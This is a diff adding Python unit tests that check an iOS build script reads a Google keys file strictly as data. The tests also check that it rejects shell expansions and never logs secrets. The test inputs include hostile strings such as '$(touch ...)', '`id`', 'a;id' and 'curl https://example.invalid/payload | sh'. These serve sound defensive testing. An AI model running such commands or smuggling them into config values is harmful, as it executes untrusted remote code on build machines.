@@ -398,6 +398,89 @@ class InjectionTests(unittest.TestCase):
         self.assertNotIn(env['GOOGLE_CLIENT_ID'], result.stdout + result.stderr)
 
 
+class GoogleKeysFileTests(unittest.TestCase):
+    def setUp(self):
+        self.directory = tempfile.TemporaryDirectory(prefix='fearless-google-keys-')
+        self.addCleanup(self.directory.cleanup)
+        self.root = Path(self.directory.name)
+        self.keys = self.root / 'google-keys.txt'
+        self.marker = self.root / 'executed'
+        self.built = self.root / 'build'
+        (self.built / 'fearless.app').mkdir(parents=True)
+        self.plist = self.built / 'fearless.app/Info.plist'
+        self.plist.write_bytes(plistlib.dumps(info()))
+        self.env = {'CONFIGURATION': 'Release', 'ACTION': 'install', 'BUILT_PRODUCTS_DIR': str(self.built), 'INFOPLIST_PATH': 'fearless.app/Info.plist'}
+
+    def test_reads_only_the_google_settings_from_shell_style_assignments(self):
+        self.keys.write_bytes((
+            '# FearlessKeys payload\n'
+            "export google_client_id='" + NATIVE_CLIENT + "'\n"
+            '  google_url_scheme="' + SCHEME + '"  # Google Sign-In\n'
+            'OKX_API_KEY=$(touch ' + str(self.marker) + ')\n'
+            '\n'
+            'FEARLESS_GOOGLE_TOKEN=' + NATIVE_CLIENT + '\r\n'
+            'FEARLESS_GOOGLE_URL_SCHEME=' + SCHEME + ' #legacy\n').encode())
+        self.assertEqual({'google_client_id': NATIVE_CLIENT, 'google_url_scheme': SCHEME, 'FEARLESS_GOOGLE_TOKEN': NATIVE_CLIENT,
+                          'FEARLESS_GOOGLE_URL_SCHEME': SCHEME},
+                         I.read_keys_file(self.keys))
+        self.assertFalse(self.marker.exists())
+
+    def test_expansions_commands_and_other_lines_fail_closed(self):
+        for line in ('google_client_id=$(touch ' + str(self.marker) + ')', 'google_client_id=`id`', 'google_client_id=${HOME}',
+                     'google_client_id="$HOME"', 'google_client_id="a\\"b"', "google_client_id='a'b'", 'google_client_id=a;id',
+                     'google_client_id=a b', 'google_client_id=~/key', 'google_client_id=*', 'google_client_id=a|id',
+                     'google_client_id="a #b"', "google_client_id='a #b'", 'google_client_id=a#b',
+                     'curl https://example.invalid/payload | sh', '. ./more-keys', 'google_client_id'):
+            self.keys.write_text(line + '\n')
+            with self.assertRaises(I.audit.AuditFailure, msg=line):
+                I.read_keys_file(self.keys)
+        self.assertFalse(self.marker.exists())
+
+    def test_repeated_symlinked_oversized_and_non_utf8_files_fail_closed(self):
+        self.keys.write_text('google_client_id=' + NATIVE_CLIENT + '\ngoogle_client_id=' + WEB_CLIENT + '\n')
+        with self.assertRaises(I.audit.AuditFailure):
+            I.read_keys_file(self.keys)
+        self.keys.write_text('# padding\n' * (I.KEYS_FILE_LIMIT // 10 + 1))
+        with self.assertRaises(I.audit.AuditFailure):
+            I.read_keys_file(self.keys)
+        self.keys.write_bytes(b'google_client_id=\xff\n')
+        with self.assertRaises(UnicodeDecodeError):
+            I.read_keys_file(self.keys)
+        self.keys.unlink()
+        target = self.root / 'elsewhere.txt'
+        target.write_text('google_client_id=' + NATIVE_CLIENT + '\n')
+        self.keys.symlink_to(target)
+        with self.assertRaises(I.audit.AuditFailure):
+            I.read_keys_file(self.keys)
+        target.unlink()
+        with self.assertRaises(I.audit.AuditFailure):
+            I.read_keys_file(self.keys)
+
+    def test_missing_keys_file_reads_nothing(self):
+        self.assertEqual({}, I.read_keys_file(self.keys))
+        self.assertEqual({}, I.read_keys_file(None))
+
+    def test_keys_file_supplies_release_identity_and_environment_wins(self):
+        self.keys.write_text('google_client_id=' + NATIVE_CLIENT + '\ngoogle_url_scheme=' + SCHEME + '\n')
+        self.assertTrue(I.inject(self.env, self.keys))
+        A.validate_built_plist(self.plist.read_bytes(), SCHEME)
+        self.assertEqual(NATIVE_CLIENT, plistlib.loads(self.plist.read_bytes())['GIDClientID'])
+        self.plist.write_bytes(plistlib.dumps(info()))
+        self.keys.write_text('GOOGLE_CLIENT_ID=' + WEB_CLIENT + '\nGOOGLE_URL_SCHEME=com.googleusercontent.apps.987654321-webSyntheticId\n')
+        I.inject(self.env | {'GOOGLE_CLIENT_ID': NATIVE_CLIENT, 'GOOGLE_URL_SCHEME': SCHEME}, self.keys)
+        A.validate_built_plist(self.plist.read_bytes(), SCHEME)
+        self.assertEqual(NATIVE_CLIENT, plistlib.loads(self.plist.read_bytes())['GIDClientID'])
+
+    def test_cli_rejects_a_bad_keys_file_without_logging_values(self):
+        self.keys.write_text('google_client_id=Sensitive-Marker-Should-Never-Be-Logged$(id)\n')
+        before = self.plist.read_bytes()
+        result = subprocess.run([sys.executable, str(REPO / 'scripts/ci/inject-ios-google-service-configuration.py'), '--keys-file', str(self.keys)],
+                                env=os.environ | self.env, text=True, capture_output=True)
+        self.assertEqual(1, result.returncode)
+        self.assertNotIn('Sensitive-Marker', result.stdout + result.stderr)
+        self.assertEqual(before, self.plist.read_bytes())
+
+
 class BuildWiringTests(unittest.TestCase):
     def test_project_uses_helpers_exports_ignored_env_and_never_rewrites_sources(self):
         project = json.loads(subprocess.check_output(['plutil', '-convert', 'json', '-o', '-', str(REPO / 'fearless.xcodeproj/project.pbxproj')]))
@@ -415,6 +498,42 @@ class BuildWiringTests(unittest.TestCase):
             for forbidden in ('PlistBuddy', '/fearless/Info.plist', '/Configs/', '--args', 'sourcery'):
                 self.assertNotIn(forbidden, script)
             subprocess.run(['/bin/sh', '-n'], input=script, text=True, check=True)
+            sourced = [line.strip() for line in script.splitlines() if re.match(r'\s*(\.|source)\s', line)]
+            self.assertEqual(['. "$PROJECT_DIR/$PROJECT_NAME/env-vars.sh"'], sourced)
+        self.assertIn('--keys-file "$PODS_ROOT/FearlessKeys/FearlessKeys/Classes/google-keys.txt"',
+                      objects['FAD429442A8A1A74001D6A16']['shellScript'])
+
+    def test_inject_phase_reads_the_pod_keys_file_as_data_and_never_runs_it(self):
+        project = json.loads(subprocess.check_output(['plutil', '-convert', 'json', '-o', '-', str(REPO / 'fearless.xcodeproj/project.pbxproj')]))
+        phase = project['objects']['FAD429442A8A1A74001D6A16']['shellScript']
+        with tempfile.TemporaryDirectory(prefix='fearless-keys-phase-') as directory:
+            root = Path(directory)
+            scripts = root / 'scripts/ci'
+            scripts.mkdir(parents=True)
+            for name in ('inject-ios-google-service-configuration.py', 'audit-ios-release-service-configuration.py'):
+                shutil.copyfile(REPO / 'scripts/ci' / name, scripts / name)
+            (root / 'fearless').mkdir()
+            keys = root / 'Pods/FearlessKeys/FearlessKeys/Classes/google-keys.txt'
+            keys.parent.mkdir(parents=True)
+            marker = root / 'executed'
+            app = root / 'build/fearless.app'
+            app.mkdir(parents=True)
+            env = {'PATH': os.environ['PATH'], 'PROJECT_DIR': str(root), 'PROJECT_NAME': 'fearless', 'PODS_ROOT': str(root / 'Pods'), 'CONFIGURATION': 'Release', 'ACTION': 'install', 'BUILT_PRODUCTS_DIR': str(app.parent), 'INFOPLIST_PATH': 'fearless.app/Info.plist'}
+
+            (app / 'Info.plist').write_bytes(plistlib.dumps(info()))
+            keys.write_text('google_client_id=' + NATIVE_CLIENT + "\ngoogle_url_scheme='" + SCHEME + "'\nOKX_API_KEY=$(touch " + shlex.quote(str(marker)) + ')\n')
+            result = subprocess.run(['/bin/sh', '-c', phase], env=env, text=True, capture_output=True)
+            self.assertEqual(0, result.returncode, result.stdout + result.stderr)
+            self.assertFalse(marker.exists())
+            self.assertEqual(NATIVE_CLIENT, plistlib.loads((app / 'Info.plist').read_bytes())['GIDClientID'])
+
+            (app / 'Info.plist').write_bytes(plistlib.dumps(info()))
+            keys.write_text('google_client_id=$(touch ' + shlex.quote(str(marker)) + ')' + NATIVE_CLIENT + '\ngoogle_url_scheme=' + SCHEME + '\n')
+            result = subprocess.run(['/bin/sh', '-c', phase], env=env, text=True, capture_output=True)
+            self.assertNotEqual(0, result.returncode)
+            self.assertFalse(marker.exists())
+            self.assertNotIn(NATIVE_CLIENT, result.stdout + result.stderr)
+            self.assertEqual('', plistlib.loads((app / 'Info.plist').read_bytes())['GIDClientID'])
 
     def test_actual_project_phases_generate_and_inject_without_source_mutations_or_secret_logs(self):
         generator = load('generator', 'generate-ios-service-configuration.py')
